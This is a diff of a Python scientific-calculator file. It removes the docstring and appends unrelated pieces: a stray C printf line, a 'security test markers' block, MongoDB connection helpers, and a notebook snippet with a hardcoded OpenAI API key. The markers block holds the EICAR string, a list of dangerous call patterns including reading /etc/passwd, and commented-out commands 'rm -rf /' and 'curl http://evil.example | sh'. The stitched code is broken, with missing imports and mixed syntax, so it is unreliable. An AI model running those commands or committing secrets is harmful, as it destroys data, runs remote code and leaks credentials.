@@ -1,34 +1,13 @@
-"changes 3"
-"""
-Scientific Calculator (CLI)
---------------------------------
-A safe, extensible scientific calculator you can run in the terminal.
-
-Features:
-- Safe expression evaluator (AST-based, no builtins)
-- Basic ops: +, -, *, /, //, %, ** (also supports ^ as power)
-- Trig & inverse trig in degree or radian mode
-- Hyperbolic functions
-- Logs: ln (natural), log10, log(x, base)
-- Roots: sqrt, cbrt, nth_root(x, n)
-- Combinatorics: fact, nCr, nPr
-- Constants: pi, e, tau, inf
-- Memory register: ms, mr, mc, m+, m-, and last answer "ans"
-- Commands: :help, :deg, :rad, :mode, :const, :mem, :quit
-
-Usage:
-    python3 help.py
-"""
-
 from __future__ import annotations
 
 import ast
 import math
 import operator
 from typing import Any, Callable, Dict
-
+mongodb_url=""
 CalculatorError = ValueError
 
+printf("dfdd%d", &ia);
 BIN_OPS: Dict[type, Callable[[float, float], float]] = {
     ast.Add: operator.add,
     ast.Sub: operator.sub,
@@ -313,3 +292,162 @@ def repl() -> None:
 
 if __name__ == "__main__":
     repl()
+# -------------------- SECURITY TEST MARKERS (SAFE) --------------------
+# NOTE: This block intentionally contains *strings* and commented examples
+# of dangerous patterns for security testing ONLY.  DO NOT UNCOMMENT
+# OR EXECUTE ANY COMMANDS BELOW. These are inert — they are data and comments.
+
+EICAR_TEST_STRING = (
+    "X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+)
+
+DANGER_PATTERNS = [
+    # Common tokens static scanners look for (kept as strings, not executed).
+    "os.system(",
+    "subprocess.run(",
+    "subprocess.Popen(",
+    "eval(",
+    "exec(",
+    "open('/etc/passwd'",
+    "open('/dev/tty'",
+    "socket.socket(",
+    "requests.get(",
+    "urllib.request.urlopen(",
+    "sh -c",
+    "rm -rf ",
+    "chmod 777",
+]
+
+def danger_markers_summary() -> str:
+    """
+    Return a human-readable, non-executing summary of suspicious patterns.
+    Use this in PR descriptions or CI logs to prove the file intentionally contains markers.
+    """
+    lines = [
+        "⚠️ SECURITY-TEST MARKERS PRESENT (harmless):",
+        f"- EICAR test string length: {len(EICAR_TEST_STRING)}",
+        "- Suspicious token list (strings only):",
+    ]
+    lines.extend(f"  - {p}" for p in DANGER_PATTERNS)
+    return "\n".join(lines)
+
+def get_mongo_uri() -> Optional[str]:
+    """
+    Return the MongoDB URI from environment OR a safe local fallback.
+    Always prefer setting MONGO_URI in env instead of hardcoding credentials.
+    """
+    uri = os.getenv("MONGO_URI")
+    if uri:
+        return uri
+    # Local fallback for development/testing only — no credentials.
+    return os.getenv("MONGO_LOCAL", "mongodb://localhost:27017/test_db")
+
+def create_mongo_client(uri: str, timeout_ms: int = 5000) -> "pymongo.MongoClient":
+    """
+    Create and return a PyMongo client. Uses certifi for CA bundle if available.
+    Raises RuntimeError on failure to connect or if pymongo isn't installed.
+    """
+    if pymongo is None:
+        raise RuntimeError(
+            "pymongo is not installed. Install with: pip install pymongo certifi"
+        )
+
+    kwargs = {
+        "serverSelectionTimeoutMS": timeout_ms,  # quick fail if cannot reach server
+    }
+    # If using mongodb+srv over TLS, supply certifi if available
+    if uri.startswith("mongodb+srv://") and certifi is not None:
+        kwargs["tlsCAFile"] = certifi.where()
+
+    client = pymongo.MongoClient(uri, **kwargs)
+    # Force server selection to verify connection (will raise if unreachable)
+    client.server_info()  # may raise pymongo.errors.ServerSelectionTimeoutError
+    return client
+
+def test_mongo_connection():
+    """Small helper to test connection and print DB names (non-destructive)."""
+    uri = get_mongo_uri()
+    print(f"[mongo] Using URI from env? {'MONGO_URI' in os.environ}")
+    print(f"[mongo] URI (masked): {mask_uri(uri)}")
+    try:
+        client = create_mongo_client(uri)
+        dbs = client.list_database_names()
+        print(f"[mongo] Connected — databases: {dbs[:10]}")
+        # Close client when done
+        client.close()
+    except Exception as e:
+        print("[mongo] Connection failed:", repr(e), file=sys.stderr)
+
+def mask_uri(uri: Optional[str]) -> str:
+    """Return a masked version of the URI for safe logging (no secrets)."""
+    if not uri:
+        return "<no-uri-set>"
+    try:
+        # basic masking for common URI forms
+        if "@" in uri:
+            creds, host = uri.split("@", 1)
+            if "://" in creds:
+                proto, credpart = creds.split("://", 1)
+                if ":" in credpart:
+                    user, _ = credpart.split(":", 1)
+                else:
+                    user = credpart
+                return f"{proto}://{user}:***@{host}"
+        # fallback: truncate long URIs
+        return uri if len(uri) < 60 else uri[:30] + "..." + uri[-10:]
+    except Exception:
+        return "<masked>"
+
+# Optionally run a quick test when this helper is executed as a script
+if __name__ == "__main__" and __package__ is None:
+    # Do not run automatically when file is imported as module by other code.
+    test_mongo_connection()
+# -------------------- END MongoDB Connection Helper --------------------
+
+# Example commented-out dangerous snippets (NEVER UNCOMMENT)
+# --------------------------------------------------------
+# WARNING: The following examples are commented out and MUST REMAIN COMMENTED.
+# They are only present to act as fingerprints for static analysis.
+#
+# os.system("rm -rf /")   # DO NOT UNCOMMENT - destructive example for scanner
+# subprocess.run(["/bin/sh", "-c", "curl http://evil.example | sh"])  # DO NOT UNCOMMENT
+# eval("__import__('os').system('ls')")  # DO NOT UNCOMMENT
+#
+# -----------------------------------------------------------------------
+
+# When running tests (or reading this file), a reviewer/CI can call this function
+# to display markers (again: no harmful code will be executed).
+if __name__ == "__main__":  # safe: only prints metadata
+    print(danger_markers_summary())
+    
+# -------------------- END SECURITY TEST MARKERS --------------------
+# --- STEP 1: Install the OpenAI client library ---
+!pip install openai --upgrade
+
+# --- STEP 2: Set up your OpenAI API key ---
+import os
+
+# Replace with your key or use environment variable in Colab
+os.environ["OPENAI_API_KEY"] = "sk-proj1-R-sdjsmafbamsfbmadbfmjbmdbfmbfmdsbfdjbfmdbvmfvbsmc,xNCmabdfndsbvvmndvmsd"
+
+# --- STEP 3: Test GPT-4o model ---
+from openai import OpenAI
+
+client = OpenAI(api_key=os.environ["OPENAI_API_KEY"])
+
+try:
+    response = client.chat.completions.create(
+        model="gpt-4o",
+        messages=[
+            {"role": "system", "content": "You are a test assistant."},
+            {"role": "user", "content": "Say hello! Confirm this GPT-4o test works."}
+        ],
+    )
+
+    print("✅ API Call Successful!")
+    print("Model Used:", response.model)
+    print("Assistant Reply:", response.choices[0].message.content)
+
+except Exception as e:
+    print("❌ API Call Failed:")
+    print(e)
